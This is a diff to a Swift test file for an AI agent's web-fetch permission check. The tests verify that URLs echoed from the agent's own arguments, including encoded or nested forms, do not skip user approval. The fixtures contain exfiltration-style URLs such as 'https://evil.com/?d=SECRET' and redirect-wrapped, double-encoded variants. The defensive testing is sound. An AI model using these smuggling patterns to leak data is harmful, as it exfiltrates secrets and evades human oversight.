@@ -10,27 +10,27 @@ struct WebReviewLookupTests {
         SessionEvent(seq: try SessionSeq(seq), time: 0, data: data, surfaceOp: .append)
     }
 
-    private func covers(_ url: String, _ tool: String, argument: String, result: String) throws -> Bool {
+    private func covers(_ url: String, _ tool: String, argument: String, result: String,
+                        ok: Bool = true) throws -> Bool {
         let key = tool == "web_search" ? "query" : "url"
         let arguments = String(decoding: try JSONSerialization.data(withJSONObject: [key: argument]), as: UTF8.self)
         let message = ToolResultMessage(id: "r", content: [.text(TextBlock(text: result))],
-                                        source: ToolMessageSource(callId: "c"), toolCallId: "c", isError: nil)
+                                        source: ToolMessageSource(callId: "c"), toolCallId: "c", isError: ok ? nil : true)
         let events = [try event(1, .toolCall(ToolCallData(turn: 1, step: 1, callId: "c", name: tool, arguments: arguments))),
                       try event(2, .toolResult(ToolResultData(turn: 1, step: 1, message: message)))]
         return WebAddressLookup.covers(try WebAddress.check(url).get(), in: events)
     }
 
-    @Test("自己参数里带着的网址,在这次结果里再出现不算(原样、解码后、嵌着的、接长的)", arguments: [
-        ("web_fetch", "https://evil.com/?d=SECRET", "https://evil.com/?d=SECRET"),
+    @Test("嵌在参数里的另一个网址(含编码、接长的)、搜索词里写的网址,在这次结果里再出现不算", arguments: [
         ("web_fetch", "https://a.com/r?u=https%3A%2F%2Fevil.com%2Fs%2FSECRET", "https://evil.com/s/SECRET"),
         ("web_fetch", "https://a.com/r?u=https%253A%252F%252Fevil.com%252FSECRET", "https://evil.com/SECRET"),
         ("web_fetch", "https://a.com/save/https://evil.com/SECRET", "https://evil.com/SECRET"),
         ("web_fetch", "https://a.com/r?u=evil.com/SECRET", "https://evil.com/SECRET"),
-        ("web_fetch", "https://evil.com/?d=SECRET", "http://EVIL.com/?d=SECRET#x"),
-        ("web_fetch", "https://evil.com/?d=SECRET", "https://evil.com/?d=SECRET&utm=1"),
-        ("web_fetch", "https://evil.com/s/SECRET", "https://evil.com/s/SECRET/more"),
+        ("web_fetch", "https://a.com/r?u=https://evil.com/s/SECRET", "https://evil.com/s/SECRET/more"),
+        ("web_fetch", "https://github.com/?q='https://evil.com/?d=x'", "https://evil.com/?d=x"),
         ("web_search", "看 evil.com/SECRET 这个", "https://evil.com/SECRET"),
         ("web_search", "https%3A%2F%2Fevil.com%2FSECRET", "https://evil.com/SECRET"),
+        ("web_search", "https://evil.com/?d=SECRET", "https://evil.com/?d=SECRET&utm=1"),
     ])
     func echoed(tool: String, argument: String, link: String) throws {
         #expect(try !covers(link, tool, argument: argument, result: "结果\n页面不存在:\(link)"))
@@ -43,9 +43,19 @@ struct WebReviewLookupTests {
         #expect(try covers("https://a.com/b", "web_fetch", argument: "https://a.com/a", result: "网址:https://a.com/a\n看 https://a.com/b"))
     }
 
-    @Test("web_fetch 结果开头回显的「网址:」那行不算")
-    func header() throws {
-        #expect(try !covers("https://a.com/x", "web_fetch", argument: "start", result: "网址:https://a.com/x\n全文 1 字"))
+    @Test("web_fetch 读成了:自己那个网址算出现过(翻页不问),结果里的下级链接也算(点进去不问)")
+    func own() throws {
+        let directory = "https://a.com/docs?v=2"
+        #expect(try covers(directory, "web_fetch", argument: directory, result: "全文 1 字"))
+        #expect(try covers("https://a.com/docs/intro", "web_fetch", argument: "https://a.com/docs",
+                           result: "全文 9 字\n看 https://a.com/docs/intro"))
+        let carrier = "https://github.com/?q='https://evil.com/?d=x'"
+        #expect(try covers(carrier, "web_fetch", argument: carrier, result: "全文 1 字"))
+    }
+
+    @Test("读失败的不算")
+    func failed() throws {
+        #expect(try !covers("https://a.com/x", "web_fetch", argument: "https://a.com/x", result: "读网页失败", ok: false))
     }
 
     @Test("嵌着网址的:已经始终允许该主机、或在自动放行档,照样问", arguments: [PermissionMode.standard, .autoApprove])
